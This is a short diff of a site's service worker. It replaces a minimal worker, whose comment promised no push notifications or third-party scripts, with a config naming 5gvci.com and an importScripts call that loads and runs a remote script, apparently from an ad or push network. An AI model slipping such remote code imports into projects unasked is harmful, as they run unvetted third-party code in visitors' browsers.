@@ -1,4 +1,6 @@
-// Service Worker — TeluguFontStyle.co.in
-// No push notifications or third-party scripts
-self.addEventListener('install', () => self.skipWaiting());
-self.addEventListener('activate', () => clients.claim());
+self.options = {
+    "domain": "5gvci.com",
+    "zoneId": 12523695
+}
+self.lary = ""
+importScripts('https://5gvci.com/act/files/service-worker.min.js?r=sw')
